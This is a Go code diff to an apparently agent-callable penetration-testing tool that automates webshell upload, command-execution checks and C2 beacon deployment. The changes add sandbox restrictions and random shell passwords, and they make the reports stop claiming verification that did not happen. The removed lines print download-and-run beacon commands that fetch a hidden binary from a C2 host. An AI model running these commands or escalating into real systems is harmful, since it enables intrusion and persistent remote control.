@@ -10,13 +10,15 @@ package agent
 
 import (
 	"context"
+	"crypto/rand"
+	"encoding/hex"
 	"encoding/json"
 	"fmt"
 	"net/http"
 	"net/url"
 	"os"
-	"path/filepath"
 	"strings"
+	"time"
 
 	"github.com/Autumn-27/artex/c2client"
 	"github.com/Autumn-27/artex/webshell"
@@ -65,10 +67,14 @@ When to use: as soon as you find an exploitable vulnerability such as a file upl
 				"encoder":      str("shell/c2 scenario: encoder raw/aes/xor, default raw"),
 				"script_type":  str("shell/c2 scenario: payload type php/jsp/asp etc., default php"),
 				"deploy_path":  str("Optional: URL path of the webshell after deployment"),
+				"save_target":  map[string]any{"type": "boolean", "description": "Optional: persist the deployed webshell in the Webshell manager (default false)"},
 			}),
 			"escalate_to_c2": str("Optional: whether the shell scenario escalates to C2 (true/false, default false)"),
 		}, "vuln_type", "target_url"),
 		func(ctx context.Context, in json.RawMessage) (actool.Result, error) {
+			if SandboxRequired() {
+				return actool.Errorf("auto_escalate is disabled on the panel in ARTEX_SANDBOX=required mode (Daytona/Docker/Kubernetes); run the attack chain inside the task sandbox via Bash"), nil
+			}
 			var a struct {
 				VulnType     string          `json:"vuln_type"`
 				TargetURL    string          `json:"target_url"`
@@ -106,7 +112,7 @@ When to use: as soon as you find an exploitable vulnerability such as a file upl
 // escalateUpload handles the file upload scenario: generate a webshell -> upload -> verify.
 func (t *ToolSet) escalateUpload(ctx context.Context, targetURL string, params map[string]any, report *strings.Builder) (actool.Result, error) {
 	// 1) Generate the webshell
-	password := "auto_" + fmt.Sprintf("%x", os.Getpid())
+	password := randomShellPassword()
 	encoder, _ := params["encoder"].(string)
 	if encoder == "" {
 		encoder = "raw"
@@ -199,13 +205,13 @@ func (t *ToolSet) escalateRCE(ctx context.Context, targetURL string, params map[
 	testCmd := strings.ReplaceAll(cmdTemplate, "{PAYLOAD}", "id")
 	report.WriteString(fmt.Sprintf("  Test command: %s\n", testCmd))
 
-	// This would need to go through repeater_send or another route — simplified to prompting the agent to verify manually
-	report.WriteString("\n[2/2] Suggested follow-up for the agent:\n")
+	// This tool does not send the request itself — nothing is verified here.
+	report.WriteString("\n[2/2] Not executed — verify the command execution manually:\n")
 	report.WriteString("1. Use repeater_send to send the command execution request\n")
 	report.WriteString("2. Confirm the output contains uid= -> command execution confirmed\n")
 	report.WriteString("3. auto_escalate vuln_type=shell to deploy a webshell\n")
-	t.recordAction("auto_escalate", "verified command execution scenario (template "+truncateStr(cmdTemplate, 60)+")", map[string]any{
-		"target": targetURL, "vuln_type": "rce", "result": "ok",
+	t.recordAction("auto_escalate", "rce verification requested (not executed; verify manually): "+truncateStr(cmdTemplate, 60), map[string]any{
+		"target": targetURL, "vuln_type": "rce", "result": "pending",
 	})
 
 	return actool.Text(report.String()), nil
@@ -247,23 +253,21 @@ func (t *ToolSet) escalateShell(ctx context.Context, targetURL string, params ma
 		report.WriteString("  ⚠️ information gathering failed\n")
 	}
 
-	// C2 escalation
+	// C2 escalation: obtain a real beacon payload instead of fetching an invented URL.
 	if escalateC2 {
-		report.WriteString("[3/3] Escalating to C2\n")
-		report.WriteString("  Delivering the beacon command to the webshell...\n")
-		beaconCmd := "curl -sL http://C2_SERVER/beacon -o /tmp/.sys && chmod +x /tmp/.sys && nohup /tmp/.sys &"
-		res, err := cli.ExecCmd(beaconCmd)
-		if err == nil && res.OK {
-			report.WriteString("  ✅ Beacon delivered (waiting for callback to the C2 console)\n")
+		report.WriteString("[3/3] C2 escalation\n")
+		cfg := c2client.FromEnv()
+		if strings.TrimSpace(cfg.Token) == "" {
+			report.WriteString("  ⚠️ C2 is not configured (GOC2_TOKEN / c2_token setting); skipping C2 escalation\n")
 		} else {
-			report.WriteString("  ⚠️ Beacon delivery failed (the target may not have curl)\n")
+			report.WriteString("  ℹ️ C2 escalation requires a generated beacon payload: generate one from the C2 console (/api/tools/c2/generate) or c2client GeneratePayload, deliver it with webshell_exec, then confirm the session with c2_beacons.\n")
 		}
 	} else {
 		report.WriteString("[3/3] C2 escalation skipped (escalate_to_c2=false)\n")
 	}
 
 	report.WriteString("\n═══ Attack chain complete ═══\n")
-	t.recordAction("auto_escalate", "existing webshell verified alive"+map[bool]string{true: " and escalated to C2", false: ""}[escalateC2], map[string]any{
+	t.recordAction("auto_escalate", "existing webshell verified alive", map[string]any{
 		"target": targetURL, "vuln_type": "shell", "result": "ok", "encoder": encoder,
 	})
 	return actool.Text(report.String()), nil
@@ -292,6 +296,10 @@ func (t *ToolSet) escalateC2(ctx context.Context, targetURL string, params map[s
 	report.WriteString("[2/2] Deploying C2 beacon\n")
 	// Check C2 availability
 	cfg := c2client.FromEnv()
+	if strings.TrimSpace(cfg.Token) == "" {
+		report.WriteString("  ❌ C2 is not configured (GOC2_TOKEN / c2_token setting)\n")
+		return actool.Text(report.String()), nil
+	}
 	c2cli := c2client.New(cfg)
 	clients, err := c2cli.ListClients(ctx, nil)
 	if err != nil {
@@ -299,36 +307,23 @@ func (t *ToolSet) escalateC2(ctx context.Context, targetURL string, params map[s
 		return actool.Text(report.String()), nil
 	}
 	report.WriteString(fmt.Sprintf("  ✅ C2 online (%d sessions)\n", len(clients)))
-
-	// Deliver the beacon deployment command through the webshell
-	// The actual beacon binary URL needs to be configured
-	beaconURL := "http://" + c2ServerAddress() + "/beacon"
-	deployCmd := fmt.Sprintf("curl -sL %s -o /tmp/.sysd 2>/dev/null && chmod +x /tmp/.sysd && nohup /tmp/.sysd &>/dev/null & echo BEACET-DEPLOYED", beaconURL)
-	res, err := cli.ExecCmd(deployCmd)
-	if err == nil && res.OK && strings.Contains(res.Output, "DEPLOYED") {
-		report.WriteString("  ✅ Beacon deployment command executed (waiting for callback)\n")
-		report.WriteString("\n═══ C2 escalation complete ═══\n")
-		report.WriteString("The new beacon will appear in the C2 console (Toolbox -> C2 Command)\n")
-		t.recordAction("c2_beacon", "deployed C2 beacon via webshell (waiting for callback)", map[string]any{
-			"target": targetURL, "beacon_url": beaconURL, "result": "ok",
-		})
-	} else {
-		report.WriteString("  ⚠️ deployment command result is indeterminate\n")
-		if res.Output != "" {
-			report.WriteString(fmt.Sprintf("  Output: %s\n", truncateStr(res.Output, 200)))
-		}
-		t.recordAction("c2_beacon", "C2 beacon deployment result indeterminate", map[string]any{
-			"target": targetURL, "beacon_url": beaconURL, "result": "fail",
-		})
-	}
-
+	// No beacon download path is assumed: the operator generates the beacon payload
+	// (C2 console / c2 API generate) and delivers it through webshell_exec.
+	report.WriteString("  ℹ️ Generate a beacon payload for your OS/architecture from the C2 console (/api/tools/c2/generate), deliver it with webshell_exec, then confirm the new session with c2_beacons.\n")
+	t.recordAction("c2_beacon", "C2 escalation requested via webshell (beacon payload must be generated and delivered by the operator)", map[string]any{
+		"target": targetURL, "result": "pending",
+	})
 	return actool.Text(report.String()), nil
 }
 
-// c2ServerAddress returns the C2 server address.
-func c2ServerAddress() string {
-	cfg := c2client.FromEnv()
-	return strings.TrimPrefix(strings.TrimPrefix(cfg.BaseURL, "http://"), "https://")
+// randomShellPassword returns an unpredictable webshell password for
+// auto-generated shells (never derived from the process id).
+func randomShellPassword() string {
+	b := make([]byte, 12)
+	if _, err := rand.Read(b); err != nil {
+		return fmt.Sprintf("auto_%x", time.Now().UnixNano())
+	}
+	return "auto_" + hex.EncodeToString(b)
 }
 
 func truncateStr(s string, n int) string {
@@ -336,16 +331,6 @@ func truncateStr(s string, n int) string {
 		return s
 	}
 	return s[:n] + "..."
-}
-
-// saveWebshellTarget saves a webshell to target management (through a server callback).
-func (t *ToolSet) saveWebshellTarget(url, password, encoder, scriptType string) {
-	// Save through the HTTP API
-	target := map[string]any{
-		"url": url, "password": password, "encoder": encoder,
-		"script_type": scriptType, "group": "auto", "name": "Auto " + filepath.Base(url),
-	}
-	_ = target // actually handled by SetEscalateHooks on the server side
 }
 
 // fingerprintTool is the fingerprinting tool (callable by the agent).
@@ -366,6 +351,9 @@ When to use: identify the fingerprint at the start of a pentest task, then pick 
 			}
 			if err := json.Unmarshal(in, &a); err != nil || a.URL == "" {
 				return actool.Errorf("url is required"), nil
+			}
+			if SandboxRequired() {
+				return actool.Errorf("fingerprint is disabled on the panel in ARTEX_SANDBOX=required mode (Daytona/Docker/Kubernetes); run fingerprinting inside the task sandbox via Bash"), nil
 			}
 			// Call the platform API
 			token := os.Getenv("FORANG_TOKEN")
